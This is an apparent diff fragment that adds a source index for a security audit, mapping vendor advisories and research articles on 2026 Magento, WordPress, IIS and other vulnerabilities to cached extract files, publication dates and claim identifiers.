+  "https://sansec.io/research/stylesmuggler-0day": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/574418cfdd60689b.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/574418cfdd60689b.html.txt], dates: "published 2026-09-05, modified 2026-10-15", claims: [7d97665378, 0919aa5402, 7f9f854369, 9003ef7a1f, 56c5f7ecc0, cf2d0771bc, 060fbeb0f2, d4cf71afa4, c9c85ab2e0, 85804e7a47, 744f571d37, b39e8fce08, 1a9dff91bd, dd6857d585, 86c4b63c3a, dd06a1a20c], also: [c1c4bfa491, cd252b5487, ad7ba6aaa6, b57b22e46e, 73f1d5c05b, 1f06f7ab60]}
+  "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/a6f7e900dd408223.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/a6f7e900dd408223.html.txt], dates: "published 2026-09-06, modified 2026-09-06", claims: [ba1c258ecf, 22413ed448, 9f908e3c17, cf2d0771bc, d4cf71afa4], also: [4170160ab7, 32f91b1549]}
+  "https://helpx.adobe.com/security/products/magento/apsb26-146.html": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/575398a084e8bc2c.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/575398a084e8bc2c.html.txt], dates: "published 2026-09-07, prints \"Last updated on Sep 7, 2026\"", claims: [9003ef7a1f, abba4a0625, 86c4b63c3a], also: [e1952e91d3, c2ca415f75]}
+  "https://security-hub.ncsc.admin.ch/#/posts/12915": {fetch: fresh, body: work/2026-12-20T1406Z-audit/quote-bodies/14af1607d2ba96b4.extract.txt, claims: [a3743fc42a], also: [ff083fd0d8]}
+  "https://asec.ahnlab.com/en/97175/": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/a2375c5dd5cec365.extract.txt, claims: [302487edb0], also: [83f0f36f14]}
+  "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/d97f6b975dc6d32a.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/d97f6b975dc6d32a.html.txt], dates: "published 2026-12-09", claims: [b4423c8394]}
+  "https://status.etherscan.io/incidents/q6ybsk24b2rw": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/b04186c9ee0bb64f.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/b04186c9ee0bb64f.html.txt], claims: [d0194cae36], also: [7808913be2]}
+  "https://cert-portal.siemens.com/productcert/html/ssa-774070.html": {fetch: fresh, body: work/2026-12-20T1406Z-audit/quote-bodies/ac68eb2d8b16d496.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/ac68eb2d8b16d496.html.txt], claims: [bdba0ccc92]}
+  "https://ressl.ch/blog/cve-2026-87902-wordpress/": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/26a6c69fd39d2bd9.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/26a6c69fd39d2bd9.html.txt], dates: "published 2026-09-22, modified 2026-09-22", claims: [8f6a0aeaeb, 4956289ab4, 356151b12c], also: [e3e7031436]}
+  "https://www.wordfence.com/blog/2026/09/psa-critical-unauthenticated-path-traversal-vulnerability-patched-in-wordpress-core/": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/e51fa09dfdf71e8a.extract.txt, claims: [b7584363ee], also: [eb0c4f77be]}
+  "https://www.synology.com/en-global/support/security/Synology_SA_26_20": {fetch: fresh, body: work/2026-12-20T1406Z-audit/quote-bodies/b48f79c7cb072069.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/b48f79c7cb072069.html.txt], claims: [148d87a838, d7f5da9dad], also: [9298d44e78, 7c30a4e59d]}
+  "https://access.redhat.com/security/cve/CVE-2026-114461": {fetch: fresh, body: work/2026-12-20T1406Z-audit/quote-bodies/7706b68226bd96c1.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/7706b68226bd96c1.html.txt], claims: [57c6f1a021], also: [6bef880803, 2cb919d214]}
+  "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748": {fetch: fresh, body: work/2026-12-20T1406Z-audit/quote-bodies/dfda7a508010ed2f.extract.txt, dates: "published 2026-12-08, modified 2026-12-09", also: [53bd834ef7]}
+  "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/33ec5703b8636869.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/33ec5703b8636869.html.txt], also: [c7e4910ce6]}
+  "https://www.vulncheck.com/blog/cve-2026-142748-nemesiis": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/106d903522f1e23b.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/106d903522f1e23b.html.txt], dates: "printed 2026-12-08", also: [bf38ce31a5]}
+  "https://cert.europa.eu/publications/security-advisories/2026-022/": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/6fba50ef58cbfb94.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/6fba50ef58cbfb94.html.txt], also: [25b0bb1dab]}
